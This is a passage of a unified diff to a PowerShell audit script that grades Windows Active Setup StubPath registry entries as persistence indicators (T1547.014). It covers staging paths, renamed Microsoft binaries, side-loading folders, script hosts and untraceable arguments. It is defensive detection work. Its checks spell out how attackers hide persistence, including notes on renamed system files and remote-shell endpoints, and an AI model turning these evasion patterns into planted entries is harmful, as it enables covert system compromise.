+        if ($stg.Count) { return @{ Sev = 'CRITICAL'; Tier = 'raised'; File = ''; Line = "[CRITICAL] $label StubPath runs $(Get-CleanText ([string]$stg[0])) from a staging path $tail -- the file is not there yet: $s $tech" } }
+        if (([string]$r.Unsure).Length -gt 0) { return @{ Sev = 'WARNING'; Tier = 'raised'; File = ''; Line = "[WARNING] $label names $named, which is not on disk, and the line can also be read as $(Get-CleanText ([string]$r.Unsure)), which this check does not take for the program -- so it cannot say that nothing runs: $s $tech." } }
+        if ($r.Truncated) { return @{ Sev = 'WARNING'; Tier = 'raised'; File = ''; Line = "[WARNING] $label names $named, which is not on disk, and the line has more words than this check reads as a path ($($script:MaxTries)), so it cannot say that nothing runs: $s $tech." } }
         $outside = @($tried | Where-Object { -not (Test-AdminOnlyPath $_ $SystemRoot) })
         if ($tried.Count -eq 0 -or $outside.Count) {
             $where = $named
             if ($outside.Count) { $where = Get-CleanText ([string]$outside[0]) }
-            return @{ Sev = 'WARNING'; File = ''; Line = "[WARNING] $label names $where, which is not on disk, in a folder a standard user may be able to write to: a file placed there later runs $tail -- a left-behind entry, or one waiting for its file: $s (T1547.014)." }
+            return @{ Sev = 'WARNING'; Tier = 'raised'; File = ''; Line = "[WARNING] $label names $where, which is not on disk, in a folder a standard user may be able to write to: a file placed there later runs $tail -- a left-behind entry, or one waiting for its file: $s $tech." }
         }
-        return @{ Sev = 'OK'; File = ''; Line = "[INFO] $label names $named, which is not on disk -- a stale entry under a folder only an administrator can write: Windows' attempt fails and nothing runs. ($s)" }
+        return @{ Sev = 'OK'; Tier = 'listed'; File = ''; Line = "[INFO] $label names $named, which is not on disk -- a stale entry under a folder that by its name only an administrator can write (its permissions were not read): Windows' attempt fails and nothing runs. ($s)" }
     }
-    $p = [string]$r.Program
-    $pv = Get-CleanText $p
-    $f = $r.Facts
-    if (Test-StagingText $p) { return @{ Sev = 'CRITICAL'; File = ''; Line = "[CRITICAL] $label StubPath runs $pv from a staging path ${tail}: $s (T1547.014)" } }
+    if (Test-StagingText $p) { return @{ Sev = 'CRITICAL'; Tier = 'raised'; File = ''; Line = "[CRITICAL] $label StubPath runs $pv from a staging path ${tail}: $s $tech" } }
     if ((Test-PerUserText $p $pu) -or (Test-PerUserText (Get-FirstToken $x) $pu)) {
-        return @{ Sev = 'WARNING'; File = $p; Line = "[WARNING] $label StubPath names a program inside each user's own profile ($pv on this account): what runs $tail is whatever each user has there, and this audit sees only its own account's copy: $s (T1547.014)." }
+        return @{ Sev = 'WARNING'; Tier = 'raised'; File = $p; Line = "[WARNING] $label StubPath names a program inside each user's own profile ($pv on this account): what runs $tail is whatever each user has there, and this audit sees only its own account's copy: $s $tech." }
     }
-    $leaf = (Get-WinLeaf $p).ToLowerInvariant()
+    if (([string]$r.Twin).Length -gt 0) {
+        return @{ Sev = 'WARNING'; Tier = 'raised'; File = $p; Line = "[WARNING] $label StubPath names a program without its folder, and Windows holds that name twice ($pv and $(Get-CleanText ([string]$r.Twin))): which one runs depends on the program that starts the command -- read both: $s $tech." }
+    }
+    $leaf = Get-AsciiFold (Get-WinLeaf $p)
     $lv = Get-CleanText $leaf
-    if ($script:ScriptExt -contains ([regex]::Match($leaf, '\.[^.]*$').Value)) { return @{ Sev = 'WARNING'; File = $p; Line = "[WARNING] $label StubPath runs a script file ${tail}: $s -- read what it runs (T1547.014)." } }
+    if (Test-InList ([regex]::Match($leaf, '\.[^.]*\z').Value) $script:ScriptExt) { return @{ Sev = 'WARNING'; Tier = 'raised'; File = $p; Line = "[WARNING] $label StubPath runs a script file ${tail}: $s -- read what it runs $tech." } }
     $st = [string]$f.State
-    if ($st -eq 'unread') { return @{ Sev = 'WARNING'; File = ''; Line = "[WARNING] $label names $pv, whose file could not be read ($($f.Why)) -- not graded: $s (T1547.014)." } }
-    if ($st -eq 'unverified') { return @{ Sev = 'WARNING'; File = $p; Line = "[WARNING] $label runs $pv $tail, and its signature could not be verified ($($f.Why)): $s (T1547.014)." } }
-    if ($st -ne 'signed') { return @{ Sev = 'WARNING'; File = $p; Line = "[WARNING] $label runs $pv $tail, and it is not validly signed ($($f.Status)): $s (T1547.014)." } }
-    $cls = Get-ProgramClass -Path $p -Facts $f -SystemRoot $SystemRoot
+    if ($st -eq 'unread') { return @{ Sev = 'WARNING'; Tier = 'raised'; File = ''; Line = "[WARNING] $label names $pv, whose file could not be read ($(Get-CleanText ([string]$f.Why))) -- not graded: $s $tech." } }
+    if ($st -eq 'unverified') { return @{ Sev = 'WARNING'; Tier = 'raised'; File = $p; Line = "[WARNING] $label runs $pv $tail, and its signature could not be verified ($(Get-CleanText ([string]$f.Why))): $s $tech." } }
+    if ($st -ne 'signed') { return @{ Sev = 'WARNING'; Tier = 'raised'; File = $p; Line = "[WARNING] $label runs $pv $tail, and it is not validly signed ($($f.Status)): $s $tech." } }
+    $cn = Get-CleanText ([string]$f.CN)
     if ($cls.Renamed) {
-        return @{ Sev = 'WARNING'; File = $p; Line = "[WARNING] $label StubPath runs $pv, which is Microsoft's $(Get-CleanText ([string]$cls.Original)) under another name, ${tail}: $s -- a system program under a borrowed name is how its own name is kept out of sight (T1547.014)." }
+        if (Test-MicrosoftSigner ([string]$f.CN)) { return @{ Sev = 'WARNING'; Tier = 'raised'; File = $p; Line = "[WARNING] $label StubPath runs $pv, which is Microsoft's $(Get-CleanText ([string]$cls.Original)) under another name, ${tail}: $s -- a system program under a borrowed name is how its own name is kept out of sight $tech." } }
+        return @{ Sev = 'WARNING'; Tier = 'raised'; File = $p; Line = "[WARNING] $label StubPath runs $pv (signed by $cn), which sits where Chrome's own installer belongs but was built as '$(Get-CleanText ([string]$cls.Original))', ${tail}: $s -- read what it is $tech." }
     }
+    # The line found a program, and an earlier reading of the same line names
+    # something else that may be there. CreateProcess takes the one found
+    # here; how Windows starts a StubPath is not measured.
+    if (([string]$r.Unsure).Length -gt 0) {
+        $what = 'a path this audit may not open'
+        if ($r.UnsureIsFile) { $what = 'a file that is there' }
+        return @{ Sev = 'WARNING'; Tier = 'raised'; File = $p; Line = "[WARNING] $label StubPath runs $pv by one reading of the line, but an earlier reading of it names $what ($(Get-CleanText ([string]$r.Unsure))): which one runs $tail depends on how Windows reads the line -- read both: $s $tech." }
+    }
+    # Written with its full path -- drive, folders, extension -- and found at
+    # its first reading: only then is there one file this line can mean.
+    $plain = (($r.Quoted -or $r.At -eq 0) -and [bool]$r.Full)
     if ($cls.Kind -eq 'scripthost') {
         # `cmd /D /C start <full path>.exe ...` runs that program: grade it
-        # as the whole line. Only that shape -- cmd.exe itself in its own
-        # folder, a full path with its .exe and nothing in it cmd splits a
-        # name on, a file that exists, nothing cmd would expand or chain,
-        # and once. Any other `start` is found by cmd's own rules (.COM
-        # before .EXE, file associations), not these.
-        if ($Depth -eq 0 -and $leaf -eq 'cmd.exe' -and $p -match ('^(?i)' + [regex]::Escape($SystemRoot.TrimEnd('\')) + '\\(?:System32|SysWOW64)\\cmd\.exe$') -and $x -notmatch '[&|<>^%!"()@]') {
-            $c = [regex]::Match([string]$r.Rest, '^(?i)[ \t]*(?:/D[ \t]+)?/C[ \t]+start[ \t]+([A-Za-z]:\\[^ \t,;=]*\.exe)((?:[ \t].*)?)$')
+        # as the whole line. Only that shape (with /D: without it cmd first
+        # runs whatever its AutoRun value holds) -- Microsoft's own cmd.exe in
+        # its own folder, written with its full path, a full path with its
+        # .exe and nothing in it cmd splits a name on, a file that exists,
+        # nothing cmd would expand or chain, and once. Any other `start` is
+        # found by cmd's own rules (.COM before .EXE, file associations),
+        # not these.
+        if ($Depth -eq 0 -and $plain -and $cls.Sure -and (Test-Same $leaf 'cmd.exe') -and $x -cnotmatch '[&|<>^%!"()@]') {
+            $rest = [string]$r.Rest
+            $c = [regex]::Match((Get-AsciiFold $rest), '^[ \t]*/d[ \t]+/c[ \t]+start[ \t]+([a-z]:\\[^ \t,;=]*\.exe)((?:[ \t].*)?)\z')
             if ($c.Success) {
-                $inner = Get-FileFacts $c.Groups[1].Value $Probe $DriveKind
-                if (@('signed', 'unsigned', 'unverified', 'unread') -contains [string]$inner.State) {
-                    return (Get-StubVerdict -Component $Component -Stub ($c.Groups[1].Value + $c.Groups[2].Value) -IsInstalled $IsInstalled -Kind 'String' -Probe $Probe -DriveKind $DriveKind -Which $Which -SystemRoot $SystemRoot -SystemDrive $SystemDrive -Shown $s -Depth 1)
+                # Cut from the text as written (folding keeps positions).
+                $innerPath = $rest.Substring($c.Groups[1].Index, $c.Groups[1].Length)
+                $innerArgs = $rest.Substring($c.Groups[2].Index, $c.Groups[2].Length)
+                $inner = Get-FileFacts $innerPath $Probe $DriveKind
+                if (Test-Present $inner) {
+                    return (Get-StubGrade -Component $Component -Stub ($innerPath + $innerArgs) -Probe $Probe -DriveKind $DriveKind -Which $Which -SystemRoot $SystemRoot -SystemDrive $SystemDrive -Shown $s -Depth 1)
                 }
             }
         }
-        return @{ Sev = 'WARNING'; File = $p; Line = "[WARNING] $label StubPath runs a script host ${tail}: $s -- read what it runs (T1547.014)." }
+        return @{ Sev = 'WARNING'; Tier = 'raised'; File = $p; Line = "[WARNING] $label StubPath runs a script host ${tail}: $s -- read what it runs $tech." }
     }
     if ($cls.Kind -eq 'interpreter') {
-        return @{ Sev = 'WARNING'; File = $p; Line = "[WARNING] $label StubPath runs a script host ($lv, an interpreter) ${tail}: $s -- read what it runs (T1547.014)." }
+        return @{ Sev = 'WARNING'; Tier = 'raised'; File = $p; Line = "[WARNING] $label StubPath runs a script host ($lv, an interpreter) ${tail}: $s -- read what it runs $tech." }
     }
     if ($cls.Kind -eq 'ms-other') {
         $where = ''
-        if (-not (Test-AdminOnlyPath $p $SystemRoot)) { $where = " It sits outside the Windows and Program Files folders of the system drive, where a system file copied to load what lies beside it would be." }
-        return @{ Sev = 'WARNING'; File = $p; Line = "[WARNING] $label StubPath runs $pv, a Microsoft program this check knows no Active Setup use for, ${tail}: $s -- read what it does; its signature says who made the program, not what it is told to do.$where (T1547.014)." }
+        if (-not (Test-AdminOnlyPath $p $SystemRoot)) { $where = " It sits in a folder a standard user may be able to write to, where a system file copied to load what lies beside it would be." }
+        return @{ Sev = 'WARNING'; Tier = 'raised'; File = $p; Line = "[WARNING] $label StubPath runs $pv, a Microsoft program this check knows no Active Setup use for, ${tail}: $s -- read what it does; its signature says who made the program, not what it is told to do.$where $tech." }
     }
     if ($cls.Kind -eq 'vendor') {
         # A signed program in a folder a standard user may write to can be
@@ -1223,76 +1680,103 @@ function Get-StubVerdict {
         # side-loading): the signature covers the program as it is today,
         # not what lies next to it.
         if (-not (Test-AdminOnlyPath $p $SystemRoot)) {
-            return @{ Sev = 'WARNING'; File = $p; Line = "[WARNING] $label StubPath runs $pv (signed by $($f.CN)) from a folder a standard user may be able to write to, ${tail}: $s -- anyone who can write there can replace the program or place a file beside it for it to load, so check that this is software you installed (T1547.014)." }
+            return @{ Sev = 'WARNING'; Tier = 'raised'; File = $p; Line = "[WARNING] $label StubPath runs $pv (signed by $cn) from a folder a standard user may be able to write to, ${tail}: $s -- anyone who can write there can replace the program or place a file beside it for it to load, so check that this is software you installed $tech." }
         }
-        $v = Get-VendorArgConcern -Rest ([string]$r.Rest) -Probe $Probe -DriveKind $DriveKind -SystemRoot $SystemRoot
-        if ($null -ne $v) {
-            $vt = Get-CleanText ([string]$v.Text)
-            if ($v.Kind -eq 'staged') { return @{ Sev = 'CRITICAL'; File = $p; Line = "[CRITICAL] $label StubPath hands a file in a staging path ($vt) to $lv ${tail}: $s (T1547.014)" } }
-            if ($v.Kind -eq 'url') { return @{ Sev = 'WARNING'; File = $p; Line = "[WARNING] $label StubPath hands $lv an address ($vt) ${tail}: $s -- what comes back from it is not something a signature covers (T1547.014)." } }
-            if ($v.Kind -eq 'unc' -or $v.Kind -eq 'notlocal') { return @{ Sev = 'WARNING'; File = $p; Line = "[WARNING] $label StubPath hands $lv a path that is not a plain file on a local fixed drive ($vt) -- not opened by this audit; what is there is used ${tail}: $s (T1547.014)." } }
-            if ($v.Kind -eq 'endpoint') { return @{ Sev = 'WARNING'; File = $p; Line = "[WARNING] $label StubPath hands $lv a network endpoint ($vt) ${tail}: $s -- a tunnel or a remote shell needs no file, only somewhere to connect (T1547.014)." } }
-            if ($v.Kind -eq 'host') { return @{ Sev = 'WARNING'; File = $p; Line = "[WARNING] $label StubPath hands the work on to another host ($vt) through $lv ${tail}: $s -- read what it runs (T1547.014)." } }
-            if ($v.Kind -eq 'unsigned') { return @{ Sev = 'WARNING'; File = $p; Line = "[WARNING] $label StubPath hands $lv a file that is not validly signed ($vt) ${tail}: $s (T1547.014)." } }
-            if ($v.Kind -eq 'prestaged') { return @{ Sev = 'WARNING'; File = $p; Line = "[WARNING] $label StubPath hands $lv a file that is not there ($vt), in a folder a standard user may be able to write to: a file placed there later is used ${tail}: $s (T1547.014)." } }
-            if ($v.Kind -eq 'relative') { return @{ Sev = 'WARNING'; File = $p; Line = "[WARNING] $label StubPath hands $lv a code file by a relative name ($vt) that this check cannot place: $s -- read it by hand (T1547.014)." } }
-            return @{ Sev = 'WARNING'; File = $p; Line = "[WARNING] $label StubPath hands $lv arguments this check cannot read ($vt): $s -- read it by hand (T1547.014)." }
+        # This check does not know the program, so it cannot tell what a
+        # path, a number, an address or a quoted string handed to it is for.
+        $bad = Get-UnaccountedVendorArg ([string]$r.Rest)
+        if ($bad.Length -gt 0) {
+            return @{ Sev = 'WARNING'; Tier = 'raised'; File = $p; Line = "[WARNING] $label StubPath hands $lv (signed by $cn) something this check cannot account for ($(Get-CleanText $bad)) ${tail}: $s -- a signature says who made a program, not what it is told to do; check that this is software you installed $tech." }
         }
-        # Listed, not cleared: the signature says who made it, and nothing
-        # in what it is handed is recognisably code, an address or a host.
-        # What the program itself does is not something this check knows.
-        return @{ Sev = 'OK'; File = $p; Line = "[INFO] $label runs $pv (signed by $($f.CN)), another vendor's program: this check judged its signature and what it is handed, not what it does <- $s" }
+        # Listed, not cleared: the signature says who made it, and it is
+        # handed nothing but plain switches. What the program itself does is
+        # not something this check knows.
+        return @{ Sev = 'OK'; Tier = 'listed'; File = $p; Line = "[INFO] $label runs $pv (signed by $cn), another vendor's program handed nothing but plain switches: this check judged its signature and its arguments, not what it does <- $s" }
     }
     # A known setup program at its own location: every argument is accounted
     # for, or the line is named.
-    $acct = Get-StockArgAccount -Kind ([string]$cls.Kind) -Rest ([string]$r.Rest) -Leaf $leaf
     if (-not $acct.Ok) {
-        return @{ Sev = 'WARNING'; File = $p; Line = "[WARNING] $label StubPath hands $lv something this check cannot account for ($(Get-CleanText ([string]$acct.Why))) ${tail}: $s -- read what it is (T1547.014)." }
+        return @{ Sev = 'WARNING'; Tier = 'raised'; File = $p; Line = "[WARNING] $label StubPath hands $lv something this check cannot account for ($(Get-CleanText ([string]$acct.Why))) ${tail}: $s -- read what it is $tech." }
     }
-    $hostDir = $p.Substring(0, [Math]::Max(0, $p.LastIndexOf('\')))
-    $sysRx = '^(?i)' + [regex]::Escape($SystemRoot.TrimEnd('\')) + '\\(?:System32|SysWOW64)\\[^\\]+$'
-    $known = [bool]$acct.Known
-    $shownTarget = $pv; $shownCN = [string]$f.CN; $first = $true; $stale = ''; $detail = ''
+    $hostDir = $p.Substring(0, [Math]::Max(0, (Get-LastIndexOf $p '\')))
+    $known = ([bool]$acct.Known -and [bool]$cls.Sure -and $plain)
+    $shownTarget = $pv; $shownCN = $cn; $first = $true; $stale = ''; $detail = ''; $loaded = 0
     foreach ($h in @($acct.Files)) {
         $g = Get-HandedFacts -Text ([string]$h.Text) -Dll ([bool]$h.Dll) -HostDir $hostDir -Probe $Probe -DriveKind $DriveKind -Which $Which -SystemRoot $SystemRoot
         $gp = Get-CleanText ([string]$g.RealPath)
-        if ($g.State -eq 'relative') { return @{ Sev = 'WARNING'; File = $p; Line = "[WARNING] $label StubPath hands $lv a relative path ($gp) that this check cannot place: $s -- read it by hand (T1547.014)." } }
-        if ($g.State -eq 'unplaced') { return @{ Sev = 'WARNING'; File = $p; Line = "[WARNING] $label StubPath names $gp for $lv without its folder, and this account's search path does not hold it: a file by that name placed on the search path would be loaded ${tail}: $s (T1547.014)." } }
-        if ($g.State -eq 'notlocal' -or $g.State -eq 'reparse') { return @{ Sev = 'WARNING'; File = $p; Line = "[WARNING] $label StubPath hands $lv a path that is not a plain file on a local fixed drive ($gp) -- not opened by this audit; what is there is used ${tail}: $s (T1547.014)." } }
-        if (Test-StagingText ([string]$g.RealPath)) { return @{ Sev = 'CRITICAL'; File = $p; Line = "[CRITICAL] $label StubPath hands a file in a staging path ($gp) to $lv ${tail}: $s (T1547.014)" } }
-        if ((Test-PerUserText ([string]$h.Text) $pu) -or (Test-PerUserText ([string]$g.RealPath) $pu)) { return @{ Sev = 'WARNING'; File = $p; Line = "[WARNING] $label StubPath hands $lv a file inside each user's own profile ($gp on this account): what is used $tail is whatever each user has there, and this audit sees only its own account's copy: $s (T1547.014)." } }
-        if ($g.State -eq 'dir') { return @{ Sev = 'WARNING'; File = $p; Line = "[WARNING] $label StubPath hands $lv a folder where a file belongs ($gp): $s -- read it by hand (T1547.014)." } }
+        if ($g.State -eq 'relative') { return @{ Sev = 'WARNING'; Tier = 'raised'; File = $p; Line = "[WARNING] $label StubPath hands $lv a relative path ($gp) that this check cannot place: $s -- read it by hand $tech." } }
+        if ($g.State -eq 'unplaced') { return @{ Sev = 'WARNING'; Tier = 'raised'; File = $p; Line = "[WARNING] $label StubPath names $gp for $lv without its folder, and this account's search path does not hold it: a file by that name placed on the search path would be loaded ${tail}: $s $tech." } }
+        if ($g.State -eq 'notlocal' -or $g.State -eq 'reparse') { return @{ Sev = 'WARNING'; Tier = 'raised'; File = $p; Line = "[WARNING] $label StubPath hands $lv a path that is not a plain file on a local fixed drive, or that runs through a link ($gp) -- not opened by this audit; what is there is used ${tail}: $s $tech." } }
+        if (Test-StagingText ([string]$g.RealPath)) { return @{ Sev = 'CRITICAL'; Tier = 'raised'; File = $p; Line = "[CRITICAL] $label StubPath hands a file in a staging path ($gp) to $lv ${tail}: $s $tech" } }
+        if ((Test-PerUserText ([string]$h.Text) $pu) -or (Test-PerUserText ([string]$g.RealPath) $pu)) { return @{ Sev = 'WARNING'; Tier = 'raised'; File = $p; Line = "[WARNING] $label StubPath hands $lv a file inside each user's own profile ($gp on this account): what is used $tail is whatever each user has there, and this audit sees only its own account's copy: $s $tech." } }
+        if ($g.State -eq 'dir') { return @{ Sev = 'WARNING'; Tier = 'raised'; File = $p; Line = "[WARNING] $label StubPath hands $lv a folder where a file belongs ($gp): $s -- read it by hand $tech." } }
         if ($g.State -eq 'absent') {
-            if (Test-AdminOnlyPath ([string]$g.RealPath) $SystemRoot) { if (-not $stale) { $stale = $gp }; continue }
-            return @{ Sev = 'WARNING'; File = $p; Line = "[WARNING] $label StubPath hands $lv a file that is not there ($gp), in a folder a standard user may be able to write to: a file placed there later is used ${tail}: $s (T1547.014)." }
+            if (Test-AdminOnlyPath ([string]$g.RealPath) $SystemRoot) { if ($stale.Length -eq 0) { $stale = $gp }; continue }
+            return @{ Sev = 'WARNING'; Tier = 'raised'; File = $p; Line = "[WARNING] $label StubPath hands $lv a file that is not there ($gp), in a folder a standard user may be able to write to: a file placed there later is used ${tail}: $s $tech." }
         }
-        if ($g.State -eq 'unread') { return @{ Sev = 'WARNING'; File = $p; Line = "[WARNING] $label StubPath hands $lv a file that could not be read (${gp}: $($g.Why)) -- not graded: $s (T1547.014)." } }
-        if ($g.State -ne 'signed') { return @{ Sev = 'WARNING'; File = $p; Line = "[WARNING] $label StubPath hands $lv a file that is not validly signed ($gp) ${tail}: $s (T1547.014)." } }
-        if (-not (Test-AdminOnlyPath ([string]$g.RealPath) $SystemRoot)) { return @{ Sev = 'WARNING'; File = $p; Line = "[WARNING] $label StubPath hands $lv a file (signed by $($g.CN)) in a folder a standard user may be able to write to ($gp) ${tail}: $s -- anyone who can write there can replace it or place a file beside it for it to load, so check that this is software you installed (T1547.014)." } }
-        if ($h.Sys -and ([string]$g.RealPath) -notmatch $sysRx) {
-            # A known call names a DLL of System32. The same names on a DLL
-            # elsewhere are another line; with text after the entry point,
-            # one this check cannot account for.
-            if ($h.Must) { return @{ Sev = 'WARNING'; File = $p; Line = "[WARNING] $label StubPath hands $lv something this check cannot account for (text after the entry point of $gp) ${tail}: $s -- read what it is (T1547.014)." } }
+        if ($g.State -eq 'unread') { return @{ Sev = 'WARNING'; Tier = 'raised'; File = $p; Line = "[WARNING] $label StubPath hands $lv a file that could not be read (${gp}: $(Get-CleanText ([string]$g.Why))) -- not graded: $s $tech." } }
+        if ($g.State -ne 'signed') { return @{ Sev = 'WARNING'; Tier = 'raised'; File = $p; Line = "[WARNING] $label StubPath hands $lv a file that is not validly signed ($gp) ${tail}: $s $tech." } }
+        $gcn = Get-CleanText ([string]$g.CN)
+        if (-not (Test-AdminOnlyPath ([string]$g.RealPath) $SystemRoot)) { return @{ Sev = 'WARNING'; Tier = 'raised'; File = $p; Line = "[WARNING] $label StubPath hands $lv a file (signed by $gcn) in a folder a standard user may be able to write to ($gp) ${tail}: $s -- anyone who can write there can replace it or place a file beside it for it to load, so check that this is software you installed $tech." } }
+        # A Microsoft file under another name than the one it was built
+        # with: scrobj.dll as helper.dll is still scrobj.dll.
+        $gleaf = Get-AsciiFold (Get-WinLeaf ([string]$g.RealPath))
+        $gorig = Get-BuiltName $g
+        $gms = Test-MicrosoftSigner ([string]$g.CN)
+        if ($gms -and $gorig.Length -gt 0 -and -not (Test-Same $gorig $gleaf)) {
+            return @{ Sev = 'WARNING'; Tier = 'raised'; File = $p; Line = "[WARNING] $label StubPath hands $lv $gp, which is Microsoft's $(Get-CleanText $gorig) under another name, ${tail}: $s -- a system file under a borrowed name is how its own name is kept out of sight $tech." }
+        }
+        # A known line names Microsoft's own DLL of that name, in System32 or
+        # SysWOW64. The same names on another file are another line -- and
+        # with text after the entry point, one this check cannot account for.
+        if ($h.Dll -and -not ($gms -and $gorig.Length -gt 0 -and (Test-InSystemDir ([string]$g.RealPath) $SystemRoot))) {
+            if ($h.Must) { return @{ Sev = 'WARNING'; Tier = 'raised'; File = $p; Line = "[WARNING] $label StubPath hands $lv something this check cannot account for (text or a value handed to $gp, which is not Windows' own file of that name) ${tail}: $s -- read what it is $tech." } }
             $known = $false
         }
-        if ($first) { $first = $false; $detail = ", handing it $gp (signed by $($g.CN))"; if ($h.Dll) { $shownTarget = $gp; $shownCN = [string]$g.CN } }
+        $loaded++
+        if ($first) { $first = $false; $detail = ", handing it $gp (signed by $gcn)"; if ($h.Dll) { $shownTarget = $gp; $shownCN = $gcn } }
     }
-    if ($stale) { return @{ Sev = 'OK'; File = ''; Line = "[INFO] $label names $stale, which is not on disk -- a stale entry under a folder only an administrator can write: Windows' attempt fails and nothing runs. ($s)" } }
-    if ($acct.ByCode) { return @{ Sev = 'OK'; File = $p; Line = "[INFO] $label has $lv repair or install a package by its product code ${tail}: $s -- msiexec.exe is validly signed (by $($f.CN)); the installed package that code names is not traced by this check." } }
-    if ($known) { return @{ Sev = 'OK'; File = $p; Line = "[OK] ${label}: $shownTarget (signed by $shownCN) <- $s" } }
+    # "Nothing runs" only when NOTHING it was handed is there.
+    if ($stale.Length -gt 0 -and $loaded -eq 0) { return @{ Sev = 'OK'; Tier = 'listed'; File = ''; Line = "[INFO] $label names $stale, which is not on disk -- a stale entry under a folder that by its name only an administrator can write (its permissions were not read): Windows' attempt fails and nothing runs. ($s)" } }
+    if ($stale.Length -gt 0) { $detail = $detail + "; $stale, which it also names, is not on disk" }
+    if ($acct.ByCode) { return @{ Sev = 'OK'; Tier = 'listed'; File = $p; Line = "[INFO] $label runs msiexec.exe on a package named by its product code ${tail}: $s -- msiexec.exe is validly signed (by $cn); the installed package that code names is not traced by this check." } }
+    $how = ''
+    if (-not $plain) { $how = ' The program is not written with its full path in one unambiguous piece, so which file runs depends on how Windows reads the line.' }
+    if ($known) { return @{ Sev = 'OK'; Tier = 'known'; File = $p; Line = "[OK] ${label}: $shownTarget (signed by $shownCN) <- $s" } }
     # Validly signed all the way down, and nothing after it that could carry
     # a payload -- but not a line Windows, Edge or Chrome is known to keep.
-    return @{ Sev = 'OK'; File = $p; Line = "[INFO] $label runs $pv (signed by $($f.CN))$detail -- validly signed, but not a line this check has on record for Windows, Edge or Chrome: listed, not cleared <- $s" }
+    return @{ Sev = 'OK'; Tier = 'listed'; File = $p; Line = "[INFO] $label runs $pv (signed by $cn)$detail -- validly signed, but not a line this check has on record for Windows, Edge or Chrome: listed, not cleared.$how <- $s" }
+}
+
+# PURE. One Active Setup entry: its value kind, its switch, its grade. An
+# entry Windows does not run now (a DWORD IsInstalled of 0) is graded all
+# the same: a switched-off command that would be raised is evidence in
+# itself, and one registry write away from running.
+function Get-StubVerdict {
+    param([string]$Component, [string]$Stub, [string]$IsInstalled, [string]$Kind = 'String',
+          [scriptblock]$Probe, [scriptblock]$DriveKind, [scriptblock]$Which,
+          [string]$SystemRoot = $env:SystemRoot, [string]$SystemDrive = '')
+    $label = "Active Setup '$Component'"
+    if ($Kind.Length -gt 0 -and -not (Test-InList $Kind @('String', 'ExpandString'))) {
+        return @{ Sev = 'WARNING'; Tier = 'raised'; File = ''; Line = "[WARNING] $label StubPath is not text: the value is stored as $Kind, which no setup program writes there -- read it by hand (T1547.014)." }
+    }
+    $g = Get-StubGrade -Component $Component -Stub $Stub -Probe $Probe -DriveKind $DriveKind -Which $Which -SystemRoot $SystemRoot -SystemDrive $SystemDrive
+    if (-not (Test-Same ([string]$IsInstalled) '0')) { return $g }
+    $s = Get-CleanText (([string]$Stub).Trim(' ', "`t", "`r", "`n"))
+    if ($s.Length -gt 300) { $s = $s.Substring(0, 300) + '...' }
+    if ($g.Sev -eq 'OK') { return @{ Sev = 'OK'; Tier = 'off'; File = ''; Line = "[INFO] $label is switched off (IsInstalled=0), so Windows does not run it: $s" } }
+    $inner = ([string]$g.Line) -creplace '^\[(?:WARNING|CRITICAL)\] ', ''
+    return @{ Sev = 'WARNING'; Tier = 'raised'; File = [string]$g.File; Line = "[WARNING] $label StubPath is switched off (IsInstalled=0), so Windows does not run it now -- but the command it holds would be raised if it were switched on, and one registry change does that. As it would read: $inner" }
 }
 
 # PURE. All Installed Components roots. $Roots: @( @{ Root; Required; State =
-# ok|nokey|unreadable; Error; Unread = @(names); Entries = @( @{ Key; Name;
-# Stub; StubKind; IsInstalled } ) } ).
+# ok|nokey|unreadable; Error; Unread = @(names); More (component keys not
+# opened); Entries = @( @{ Key; Name; Stub; StubKind; IsInstalled } ) } ).
 function Get-ActiveSetupReport {
     param([object[]]$Roots, [scriptblock]$Probe, [scriptblock]$DriveKind, [scriptblock]$Which, [string]$SystemRoot = $env:SystemRoot, [string]$SystemDrive = '')
     $lines = New-Object System.Collections.Generic.List[string]
     $sev = 'OK'; $gap = 'OK'; $n = 0
+    $tiers = @{ known = 0; listed = 0; off = 0 }
     $hits = New-Object System.Collections.Generic.List[object]
     foreach ($r in @($Roots)) {
         if ($r.State -eq 'nokey') {
@@ -1311,100 +1795,152 @@ function Get-ActiveSetupReport {
         $seen = 0
         foreach ($e in @($r.Entries)) {
             $kind = [string]$e.StubKind
-            if (-not $kind) { $kind = 'String' }
-            if (@('String', 'ExpandString') -contains $kind -and -not ([string]$e.Stub).Trim(' ', "`t", "`r", "`n")) { continue }
+            if ($kind.Length -eq 0) { $kind = 'String' }
+            if ((Test-InList $kind @('String', 'ExpandString')) -and ([string]$e.Stub).Trim(' ', "`t", "`r", "`n").Length -eq 0) { continue }
             $seen++
             if ($seen -gt $script:MaxEntries) { continue }
             $n++
             # A component's key and name are chosen by whoever wrote the
-            # entry: one line, no control characters, and no apostrophe to
-            # end the quoted label early.
+            # entry: one line, plain ASCII, and no apostrophe to end the
+            # quoted label early.
             $comp = Get-CleanText ([string]$e.Key)
-            if ($e.Name) { $comp = "$comp ($(Get-CleanText ([string]$e.Name)))" }
-            $comp = $comp -replace "'", ''
-            $x = Get-StubVerdict -Component $comp -Stub ([string]$e.Stub) -IsInstalled ([string]$e.IsInstalled) -Kind $kind -Probe $Probe -DriveKind $DriveKind -Which $Which -SystemRoot $SystemRoot -SystemDrive $SystemDrive
+            if (([string]$e.Name).Length -gt 0) { $comp = "$comp ($(Get-CleanText ([string]$e.Name)))" }
+            $comp = $comp.Replace("'", '')
+            if ($comp.Length -gt 160) { $comp = $comp.Substring(0, 160) + '...' }
+            # A fault inside this check must never read as a clean line, or
+            # as no line: it is named on the entry it happened on.
+            $x = $null; $fault = ''
+            try { $x = Get-StubVerdict -Component $comp -Stub ([string]$e.Stub) -IsInstalled ([string]$e.IsInstalled) -Kind $kind -Probe $Probe -DriveKind $DriveKind -Which $Which -SystemRoot $SystemRoot -SystemDrive $SystemDrive }
+            catch { $x = $null; $fault = Get-OneLine ([string]$_.Exception.Message) }
+            if (-not ($x -is [hashtable]) -or ([string]$x.Line).Length -eq 0 -or -not (Test-InList ([string]$x.Sev) @('OK', 'WARNING', 'CRITICAL'))) {
+                if ($fault.Length -eq 0) { $fault = 'it gave no verdict' }
+                $x = @{ Sev = 'WARNING'; Tier = 'raised'; File = ''; Line = "[WARNING] Active Setup '$comp' StubPath could not be graded -- this check failed on it ($(Get-CleanText $fault)); read the entry by hand (T1547.014)." }
+            }
             $lines.Add($x.Line)
-            if ($x.Sev -ne 'OK') { $sev = Get-MaxSev $sev $x.Sev; $hits.Add(@{ Key = (Join-WinPath $r.Root ([string]$e.Key)); File = [string]$x.File }) }
